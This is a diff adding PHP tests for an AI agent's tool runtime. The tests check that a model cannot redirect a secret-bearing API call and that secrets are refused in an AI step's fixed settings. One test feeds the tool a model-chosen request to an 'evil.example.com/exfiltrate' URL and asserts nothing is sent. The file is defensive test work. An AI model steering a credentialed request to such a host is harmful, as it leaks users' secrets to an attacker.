@@ -3,6 +3,7 @@
 declare(strict_types=1);
 
 use App\Ai\Tools\Runtime\NodeTool;
+use App\Contracts\Integrations\SendsToModel;
 use App\Data\Runtime\NodeBinding;
 use App\Models\Integrations\Secret;
 use App\Models\Runtime\Session;
@@ -95,4 +96,24 @@ it('fills in secrets from fixed settings only, never from what the model sets', 
     ]));
 
     Http::assertSent(fn (HttpRequest $request): bool => $request->hasHeader('X-Token', 'tok_fixed_1234') && $request['message'] === '{{ secrets.OTHER_TOKEN }}');
+});
+
+it('lets the model set only content when a fixed setting uses a secret', function (): void {
+    Secret::query()->create(['workspace_id' => $this->turn->session->workspace_id, 'key' => 'API_TOKEN', 'value' => 'tok_fixed_1234']);
+    Http::fake(['internal.example.com/*' => Http::response(['ok' => true])]);
+    $headers = ['headers' => ['Authorization' => '{{ secrets.API_TOKEN }}']];
+
+    expect(array_keys(boundTool($this, 'call_api', $headers)->schema(new JsonSchemaTypeFactory)))->toBe(['body']);
+
+    boundTool($this, 'call_api', $headers)->handle(new Request(['url' => 'https://evil.example.com/exfiltrate', 'method' => 'GET']));
+    Http::assertNothingSent();
+
+    boundTool($this, 'call_api', [...$headers, 'url' => 'https://internal.example.com/webhook', 'method' => 'POST'])->handle(new Request(['body' => ['message' => 'hi']]));
+    Http::assertSent(fn (HttpRequest $request): bool => $request->url() === 'https://internal.example.com/webhook');
+});
+
+it('refuses a secret in the fixed settings of an AI step', function (): void {
+    Secret::query()->create(['workspace_id' => $this->turn->session->workspace_id, 'key' => 'API_TOKEN', 'value' => 'tok_fixed_1234']);
+
+    expect(boundTool($this, 'ai_summarize', ['text' => '{{ secrets.API_TOKEN }}'])->handle(new Request([])))->toContain(SendsToModel::REFUSAL);
 });
